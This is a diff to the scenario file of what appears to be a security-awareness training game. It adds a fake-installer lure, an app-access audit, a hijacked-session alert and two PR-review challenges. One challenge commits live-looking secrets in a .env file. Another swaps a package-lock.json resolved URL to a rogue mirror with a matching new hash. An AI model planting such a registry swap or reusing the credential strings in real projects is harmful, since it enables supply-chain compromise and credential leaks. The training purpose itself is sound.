@@ -38,7 +38,9 @@ const PEOPLE = {
   sam:    {name:"Sam Keller",   role:"Client · Meridian Group", color:"#DCE5F0", initials:"SK"},
   itdesk: {name:"IT Service Desk", role:"External sender",   color:"#EAEAEA", initials:"IT"},
   edgeai: {name:"EdgeAI",       role:"Assistant",            color:"#FFCBB5", initials:"AI"},
-  system: {name:"Edge Workspace", role:"System",             color:"#EAEAEA", initials:"EW"}
+  system: {name:"Edge Workspace", role:"System",             color:"#EAEAEA", initials:"EW"},
+  pairbot:{name:"edgeai-pair",  role:"bot · pair commits",   color:"#D7CFFF", initials:"ep"},
+  depbot: {name:"dependapatch", role:"bot · added 3d ago",   color:"#E3E5EA", initials:"dp"}
 };
 
 /* Ambient background chatter — pure texture, never scored. */
@@ -73,6 +75,27 @@ const DRIVE_SEED = [
   {folder:"Internal", files:[
     {name:"DE_onboarding.pdf",      meta:"Internal · 300 KB"},
     {name:"ATLAS_kickoff_agenda.docx", meta:"Your draft · 90 KB", mine:true}]}
+];
+
+/* The org's real-ish Drive integration sprawl — shown in the connected-apps audit. */
+const CONNECTED_APPS = [
+  {n:"Claude for Google Drive", s:"read all files"},
+  {n:"Claude Workspace add-on", s:"docs · sheets · slides"},
+  {n:"Claude Design", s:"read selected"},
+  {n:"OpenAI connector", s:"read all files"},
+  {n:"Grok", s:"read all files"},
+  {n:"Zapier", s:"read + write + share", warn:"3 zaps touch client folders"},
+  {n:"Slack", s:"file links"},
+  {n:"Microsoft 365 sync", s:"read + write"},
+  {n:"Lumin PDF", s:"read + write PDFs"},
+  {n:"DocHub", s:"read + write PDFs"},
+  {n:"ClickUp", s:"read all files"},
+  {n:"Lucidspark", s:"read selected"},
+  {n:"SurveyMonkey", s:"read selected"},
+  {n:"Docusign", s:"read + write"},
+  {n:"Raycast", s:"read all files"},
+  {n:"Pretty Forms Designer", s:"read + write", warn:"publisher unverified"},
+  {n:"ZIP Extractor", s:"FULL Drive access", warn:"last used 14 months ago"}
 ];
 
 /* ======================= LEVEL 1 — ONBOARDING WEEK ======================= */
@@ -151,6 +174,23 @@ const LEVEL1 = {
       ignore:{verdict:"partial", points:6, note:"You ignored it. Fine for you; the finance intern got the same mail an hour later."}
     },
     {
+      id:"a1_fake", surface:"chat", channel:"#random", delay:44000, from:"jules",
+      title:"The \"faster\" Claude download",
+      body:"ok apparently there's a new <b>Claude desktop app</b> that's way faster than the browser — grabbed it from the sponsored result: <span class='fakelink' data-href='https://claude-desktop-install.com/download' data-page='dl'>claude-desktop-install.com/download</span> 🚀 works great btw",
+      kind:"attack", threat:"Fake installer / SEO poisoning", max:15,
+      tell:"The team really does use Claude all day — which is exactly why a fake \"faster desktop app\" lands. Real apps ship only from the vendor's own domain; <b>claude-desktop-install.com</b> is a lookalike riding a paid search slot, and \"sponsored\" means <i>paid for</i>, not <i>verified</i>. An installer isn't a download, it's code execution — the blast radius is the whole laptop: browser sessions, saved tokens, client files.",
+      actions:[
+        {id:"run", label:"Download & run the installer", style:"primary", inPage:true, verdict:"fail", points:0,
+         note:"ClaudeSetup.exe installed a perfectly working chat window — with an infostealer underneath. Browser sessions, cookies and saved tokens left in the first ten minutes. The \"app\" even worked, so nothing felt wrong for a week."},
+        {id:"close", label:"Close this page", style:"ghost", inPage:true, verdict:"neutral", points:0},
+        {id:"official", label:"Get it from the official site instead", style:"ghost", verdict:"pass", points:12,
+         note:"You ignored the shortcut and went to the vendor's real domain. Solid — though the poisoned link stayed up in the channel for whoever scrolled next. Reporting it too is the full play.",
+         reply:{from:"dana", channel:"#random", text:"just pulled that link — domain registered six days ago, unsigned installer, known stealer family. official sites only for downloads, please and thank you 🙏"}}
+      ],
+      report:{verdict:"pass", points:15, note:"Dana pulled the link within minutes: six-day-old domain, unsigned installer, known stealer family. Two teammates were mid-download — your report got there first."},
+      ignore:{verdict:"partial", points:5, note:"You scrolled past. Two teammates didn't — their laptops got reimaged on Thursday."}
+    },
+    {
       id:"a1_env", surface:"chat", channel:"#eng", delay:50000, from:"marcus",
       body:"staging's throwing 500s and I'm about to get on a flight — can you ask EdgeAI what's wrong with this? pasting what I've got:<div class='codeblock'>DATABASE_URL=postgres://admin:LivePr0d2026@db.atlas-staging.io:5432/core<br>STRIPE_KEY=sk_live_51Hx93kkAtlasRetail77f2<br>ATLAS_API_TOKEN=atk_prod_9f31bb02<br><br>Error: ECONNREFUSED at pool.connect (/srv/api/db.js:112)<br>&nbsp;&nbsp;at processTicksAndRejections</div>",
       task:"Help Marcus debug the staging error", kind:"attack", threat:"Secrets in a prompt", max:20,
@@ -215,7 +255,7 @@ const LEVEL2 = {
       fromLine:"UserLoop Research &lt;contracts@userloop.io&gt;",
       external:true,
       subject:"Signature requested: UserLoop master agreement (ATLAS research)",
-      body:"Priya Nair added you as a signer on <b>UserLoop_MSA_2027.pdf</b>.<br><br><i>Context: Priya told you this morning — \"UserLoop contract's coming your way today, I've reviewed it, just needs your signature.\"</i>",
+      body:"Priya Nair added you as a signer on <b>UserLoop_MSA_2027.pdf</b> via Docusign.<br><br><i>Context: Priya told you this morning — \"UserLoop contract's coming your way today, I've reviewed it, just needs your signature.\"</i>",
       kind:"legit", threat:"Expected vendor flow", max:10,
       tell:"Expected (Priya announced it), known vendor, correct domain, no credential ask — the signature page doesn't want your password. Legit work, let it through.",
       actions:[
@@ -234,7 +274,7 @@ const LEVEL2 = {
         {s:"Read ALL files in the shared Drive", need:false},
         {s:"Read full chat history", need:false},
         {s:"Send mail as you", need:false}]},
-      tell:"A meeting notetaker needs your <b>calendar</b>. It asked for your entire Drive, your chat history, and the right to send mail as you. The pitch was the calendar; the contract was everything. Scopes are the only sentence that matters on a consent screen.",
+      tell:"A meeting notetaker needs your <b>calendar</b>. It asked for your entire Drive, your chat history, and the right to send mail as you. The pitch was the calendar; the contract was everything. Scopes are the only sentence that matters on a consent screen — and this would've been the <i>seventeenth</i> app holding Drive access, joining Claude, Grok, Zapier, Lumin and friends. Every grant is a door someone has to remember exists.",
       actions:[
         {id:"all", label:"Approve all access", style:"primary", inModal:true, verdict:"fail", points:0,
          consequence:"oauth",
@@ -352,7 +392,8 @@ const LEVEL3 = {
     text:"Deploy week for the ATLAS pilot. This level plays rougher: correct domains, real internal accounts, reasonable-sounding asks. Domain checks are no longer enough — now it's about <b>what is being asked</b>, whether the <i>channel</i> matches the ask, and what your tools do when you're not watching.",
     tips:["A real account can still be a compromised account. Judge the ask, not just the address.",
           "Agent approval cards are the last gate before an action is standing and permanent.",
-          "New dependency? Check its age and downloads before it checks your CI credentials."]
+          "New dependency? Check its age and downloads before it checks your CI credentials.",
+          "Ship-week rule: the activity feed isn't decoration. Anomalies show up there first."]
   },
   items:[
     {
@@ -376,6 +417,27 @@ const LEVEL3 = {
       ignore:{verdict:"fail", points:0, note:"Someone else approved it to make the window. CI credentials rotated over the weekend — the hard way."}
     },
     {
+      id:"t3_audit", surface:"chat", channel:"dm", delay:10000, from:"dana",
+      title:"The access review (the real Dana)",
+      body:"Morning — quarterly access review time. Can you open <b>Drive → Connected apps</b> and clean up? Rule of thumb: anything stale, over-scoped, or unverified goes. Everything stays in-app, no exports needed. No rush, by EOD is fine.",
+      task:"Review Drive's connected apps", kind:"legit", threat:"Access hygiene", max:15,
+      tell:"Study what a <b>real</b> security request looks like: normal channel, no urgency, no secrecy, and the data never leaves the building — you review access <i>inside</i> Drive. Hold that thought for later today. The right kills: <b>ZIP Extractor</b> (full Drive access, untouched for 14 months) and <b>Pretty Forms Designer</b> (unverified publisher) — stale and unvetted grants are standing doors. The AI tools the team actually uses every day? Scoped and in use — they stay.",
+      actions:[
+        {id:"open", label:"Open the connected-apps list", style:"primary", verdict:"neutral", opens:"apps"}
+      ],
+      appActions:[
+        {id:"stale", label:"Revoke the stale + unverified (ZIP Extractor, Pretty Forms)", style:"primary", verdict:"pass", points:15,
+         note:"Exactly right. A full-Drive grant nobody has used in 14 months and an unverified publisher were the real risk — tools in daily use, with scopes that match their job, got to stay. Hygiene isn't paranoia; it's inventory.",
+         reply:{from:"dana", channel:"dm", text:"ZIP Extractor had FULL Drive access since 2024?? revoked. this is why we audit. 🙏"}},
+        {id:"nukeai", label:"Revoke every AI tool to be safe", style:"ghost", verdict:"partial", points:6,
+         note:"Safe, but you just unplugged the tools the whole team uses to do their jobs — including scoped, vetted ones. Security that nukes productivity gets reversed by Friday, and then nobody trusts the next audit. Precision beats panic."},
+        {id:"leave", label:"Leave it — it's all in use anyway", style:"ghost", verdict:"fail", points:0,
+         note:"ZIP Extractor's full-Drive grant from 14 months ago stayed open — a standing door nobody remembers installing. The audit was the one chance to close it quietly."}
+      ],
+      report:{verdict:"fail", points:-5, note:"You reported the real Dana doing her actual job, through the normal channel, with no urgency and no export. (Compare that to what arrives later today…)"},
+      ignore:{verdict:"fail", points:0, note:"The review never happened. ZIP Extractor's full-Drive grant is now 15 months stale."}
+    },
+    {
       id:"a3_agent", surface:"chat", channel:"#atlas", delay:20000, from:"priya",
       body:"Busy one today — have EdgeAI prep your morning: it reads your overnight mail + new invites and gives you a rundown. One of the invites is from the ATLAS side apparently.",
       task:"Have EdgeAI prep your morning", kind:"attack", threat:"Injection via calendar invite → persistent rule", max:25,
@@ -388,6 +450,16 @@ const LEVEL3 = {
     {
       id:"a3_insider", surface:"chat", channel:"dm", delay:38000, from:"dana",
       title:"The DM from \"Dana\"",
+      anomaly:{
+        afterMs:30000,
+        lines:[["now","auth.anomaly dana@ new session · geo=UNKNOWN · mfa=SKIPPED(token)","hot"],
+               ["now","dana.session drive.export queued: HELIOS/* (2.1 GB) → external","crit"]],
+        act:"dana@ session is exporting HELIOS/* (2.1 GB) to an external target. Freeze the session?",
+        why:"Anomaly: new session, unknown location, MFA skipped via token — concurrent with the export.",
+        freeze:{points:22, label:"Froze the hijacked session from telemetry",
+          note:"You never even answered the DM — the activity feed gave it away: a brand-new session on Dana's account, MFA skipped, queuing a 2.1 GB export at 9 AM. Freezing it cut the transfer at 3%. This is what 'the feed isn't decoration' means.",
+          reply:{from:"dana", channel:"dm", text:"You FROZE my session?? …oh. Oh no. That wasn't me — I've been hijacked. Revoking everything. Great catch, that export would have been the whole engagement."}}
+      },
       body:"Hey — running the quarterly access audit and I'm slammed. Can you export the <b>HELIOS folder</b> and upload it to the review portal? Auditors need it by EOD: <span class='fakelink' data-href='https://drive-review.app/upload/de-helios'>drive-review.app/upload/de-helios</span><br><br>Don't loop the channel — audit's supposed to be low-key until the report's out.",
       kind:"attack", threat:"Compromised internal account", max:25,
       tell:"Real account. Real name. Correct internal domain. And still an attack — Dana's account was phished an hour earlier. The tells moved up a layer: security asking <b>you</b> to hand-export client files (they have admin access), an external upload target, and \"don't loop the channel\" — secrecy doing the work the lookalike domain used to do. When the ask is odd, verify the <b>person</b> on a second channel, even when the account is real.",
@@ -413,10 +485,10 @@ const LEVEL3 = {
       kind:"attack", threat:"Cross-client data ask (the polite breach)", max:15,
       tell:"Real client, real account, friendly ask — and it's still a breach. \"Anonymized\" retail-bank data from a consultancy with <i>one</i> retail-bank client anonymizes nothing. This is the attack with no attacker: just a reasonable person asking you to quietly spend another client's confidentiality. The NDA doesn't have an \"anonymized is fine\" clause.",
       actions:[
-        {id:"share", label:"Send anonymized ranges", style:"primary", verdict:"fail", points:0,
+        {id:"share", label:"Draft: \"Happy to help — anonymized ranges attached.\"", style:"primary", verdict:"fail", points:0,
          consequence:"bench",
          note:"Sam's deck cited \"a comparable retail institution's\" numbers. ATLAS recognized their own data in a competitor's boardroom within a month."},
-        {id:"decline", label:"Decline; offer public industry benchmarks instead", style:"ghost", verdict:"pass", points:15,
+        {id:"decline", label:"Draft: \"Can't share other clients' data — here are the public analyst benchmarks instead.\"", style:"ghost", verdict:"pass", points:15,
          note:"Sam took it fine — they always do. You offered public analyst benchmarks and kept both NDAs intact. Client boundaries are infrastructure too.",
          reply:{from:"sam", channel:"mail", text:"Understood — public benchmarks work. Appreciate the straight answer."}}
       ],
@@ -452,6 +524,74 @@ const LEVEL3 = {
   ]
 };
 
+/* ---- Builder-lane items: the Code pane (PR review) replaces two L2 items ---- */
+const CODE_ITEMS = [
+  {
+    id:"pr_env", surface:"code", delay:25000, from:"pairbot",
+    title:"PR #41 · the .env that hitched a ride",
+    pr:{num:41, title:"feat: wire ATLAS staging config", branch:"feat/atlas-staging-config",
+      meta:"2 files · +28 −0 · opened by edgeai-pair[bot] from your pairing session",
+      files:[
+        {name:"src/config.js", lines:[
+          {t:"ctx", s:"const cfg = loadEnv();"},
+          {t:"add", s:"export const atlas = {"},
+          {t:"add", s:"  baseUrl: cfg.ATLAS_BASE_URL,"},
+          {t:"add", s:"  apiToken: cfg.ATLAS_API_TOKEN,"},
+          {t:"add", s:"  pool: { max: Number(cfg.PG_POOL_MAX ?? 10) }"},
+          {t:"add", s:"};"}]},
+        {name:".env.staging  (new file)", lines:[
+          {t:"add", s:"ATLAS_BASE_URL=https://api.atlas-staging.io"},
+          {t:"add", s:"STRIPE_KEY=sk_live_51Hx93kkAtlasRetail77f2"},
+          {t:"add", s:"DATABASE_URL=postgres://admin:Pr0dSn0wfl@ke@db.atlas-staging.io:5432/core"},
+          {t:"add", s:"ATLAS_API_TOKEN=atk_prod_9f31bb02"},
+          {t:"add", s:"PG_POOL_MAX=20"}]}]},
+    kind:"attack", threat:"Secrets committed to the repo", max:20,
+    tell:"The config change was fine. The second file was the problem: the pairing bot swept your whole working directory into the commit, <b>.env.staging included</b> — a live Stripe key, prod DB password and client token. Git history is forever: merged once, those secrets survive every future delete, in every clone and fork. AI co-authored commits get reviewed like intern commits — file by file.",
+    actions:[
+      {id:"approve", label:"Approve & merge", style:"primary", verdict:"fail", points:0,
+       note:"Merged. The secrets now live in the repo's history permanently — deleting the file later removes nothing. The repo has 14 clones by Friday."},
+      {id:"request", label:"Request changes — secret in the diff", style:"ghost", verdict:"pass", points:20,
+       note:"You read both files, not just the headline change. Keys rotated, .env* added to .gitignore, and a pre-commit secret scan went in the same afternoon.",
+       reply:{from:"marcus", channel:"#eng", text:"yikes — the pair bot committed the actual env file?? rotating those keys now. adding a secret scan to pre-commit 🙏"}}
+    ],
+    report:{verdict:"pass", points:16, note:"Escalated. Dana rotated the keys — flagging it in review with 'Request changes' was the most direct route, but this works."},
+    ignore:{verdict:"fail", points:0, note:"Someone else approved it before standup. The keys lived in history for six weeks before anyone noticed."}
+  },
+  {
+    id:"pr_lock", surface:"code", delay:82000, from:"depbot",
+    title:"PR #42 · one line in 428",
+    pr:{num:42, title:"chore: refresh lockfile (weekly)", branch:"chore/lockfile-refresh",
+      meta:"1 file · +214 −214 · opened by dependapatch[bot]",
+      files:[
+        {name:"package-lock.json", lines:[
+          {t:"ctx", s:'  "node_modules/dayjs": {'},
+          {t:"ctx", s:'    "version": "1.11.13",'},
+          {t:"ctx", s:'    "resolved": "https://registry.npmjs.org/dayjs/-/dayjs-1.11.13.tgz"'},
+          {t:"ctx", s:"  },"},
+          {t:"skip", s:"··· 198 similar lines ···"},
+          {t:"ctx", s:'  "node_modules/de-utils": {'},
+          {t:"ctx", s:'    "version": "2.4.1",'},
+          {t:"del", s:'    "resolved": "https://registry.npmjs.org/de-utils/-/de-utils-2.4.1.tgz",'},
+          {t:"add", s:'    "resolved": "https://npm-mirror-cdn.dev/de-utils/-/de-utils-2.4.1.tgz",'},
+          {t:"del", s:'    "integrity": "sha512-xK93j…AtR77f=="'},
+          {t:"add", s:'    "integrity": "sha512-q0d21…Zf9aa=="'},
+          {t:"ctx", s:"  },"},
+          {t:"skip", s:"··· 212 more lines ···"}]}]},
+    kind:"attack", threat:"Lockfile tampering (rogue registry)", max:20,
+    tell:"Four hundred boring lines, and one that matters: a <b>resolved URL</b> swapped from registry.npmjs.org to <b>npm-mirror-cdn.dev</b> — with a new integrity hash to match the attacker's tarball. 'chore: refresh lockfile' is the perfect camouflage because nobody reads lockfile diffs. Also worth noticing: who is <i>dependapatch</i>, and who added it to the org three days ago?",
+    actions:[
+      {id:"approve", label:"Approve & merge", style:"primary", verdict:"fail", points:0,
+       note:"Merged. The next npm ci — in CI, with credentials in the environment — pulled de-utils from the attacker's mirror. The 'weekly chore' bot had been in the org for three days."},
+      {id:"request", label:"Request changes — rogue registry URL", style:"ghost", verdict:"pass", points:20,
+       note:"You found the needle: one resolved URL off the official registry, integrity hash swapped to match. Lockfile diffs are diffs too — this is why.",
+       reply:{from:"dana", channel:"#eng", text:"'dependapatch' was installed via a phished PAT three days ago. Killing the bot, pinning the registry, and yes — we read lockfile diffs now."}}
+    ],
+    report:{verdict:"pass", points:18, note:"Reported the bot itself — which surfaced the phished PAT that installed it. Either path works; the diff line was the fastest tell."},
+    ignore:{verdict:"fail", points:0, note:"Auto-merged on Friday. CI pulled from the mirror all weekend."}
+  }
+];
+LEVEL2.roleSwap = { dev: { remove:["a2_ext","t2_sync"], add: CODE_ITEMS } };
+
 const LEVELS = [LEVEL1, LEVEL2, LEVEL3];
 
 /* Mini data-flow diagrams for debrief cards (variant items may override via item.flow). */
@@ -471,7 +611,11 @@ const FLOWS = {
   a3_bench:[{l:"friendly client",k:"data"},{l:"\"anonymized\"",k:"amber"},{l:"1 retail client",k:"breach"},{l:"rival boardroom",k:"breach"}],
   t3_deploy:[{l:"CI green",k:"ok"},{l:"staging verified",k:"ok"},{l:"sign-off",k:"ok"},{l:"shipped",k:"ok"}],
   a3_savegate:[{l:"fake system popup",k:"data"},{l:"perfect timing",k:"amber"},{l:"password box",k:"breach"}],
-  a2_qr:[{l:"QR poster",k:"data"},{l:"unreadable link",k:"amber"},{l:"\"SSO required\"",k:"breach"},{l:"your password",k:"breach"}]
+  a2_qr:[{l:"QR poster",k:"data"},{l:"unreadable link",k:"amber"},{l:"\"SSO required\"",k:"breach"},{l:"your password",k:"breach"}],
+  a1_fake:[{l:"sponsored link",k:"data"},{l:"lookalike domain",k:"amber"},{l:"installer runs",k:"breach"},{l:"whole laptop",k:"breach"}],
+  pr_env:[{l:"pair-bot commit",k:"data"},{l:"2nd file in diff",k:"amber"},{l:"live keys",k:"breach"},{l:"git history, forever",k:"breach"}],
+  pr_lock:[{l:"\"chore\" PR",k:"data"},{l:"1 line in 428",k:"amber"},{l:"rogue mirror",k:"breach"},{l:"CI pulls it",k:"breach"}],
+  t3_audit:[{l:"17 connected apps",k:"data"},{l:"stale full-Drive grant",k:"amber"},{l:"revoked",k:"ok"},{l:"door closed",k:"ok"}]
 };
 
 /* "What gave it away?" — pops after you CATCH an attack. Right answer = +5 bonus. */
@@ -496,6 +640,10 @@ const TELLQ = {
     {t:"A guest Wi-Fi portal demanding your company SSO password", ok:true},
     {t:"QR codes are always malicious"},
     {t:"Real caterers never ask about dietary picks by mail"}],
+  a1_fake:[
+    {t:"The download domain isn't the vendor's own site", ok:true},
+    {t:"Jules doesn't have install rights on team laptops"},
+    {t:"Desktop apps are never faster than the browser"}],
   a2_call:[
     {t:"Urgency + secrecy + a switch to a personal address", ok:true},
     {t:"The waveform looked synthetic"},
@@ -504,6 +652,14 @@ const TELLQ = {
     {t:"A one-file summary never needs Drive-wide read + mail send", ok:true},
     {t:"Client PDFs are always poisoned"},
     {t:"The file name had a version number in it"}],
+  pr_env:[
+    {t:"The diff's second file was a live .env — keys included", ok:true},
+    {t:"Bots aren't allowed to open pull requests"},
+    {t:"Config changes always smuggle secrets"}],
+  pr_lock:[
+    {t:"One resolved URL left the official npm registry", ok:true},
+    {t:"Lockfiles should never change in a weekly chore"},
+    {t:"The +214 −214 line count is a known malware signature"}],
   a3_dep:[
     {t:"A 2-day-old package, 3 downloads, with a postinstall script", ok:true},
     {t:"Marcus approved it too quickly to be careful"},
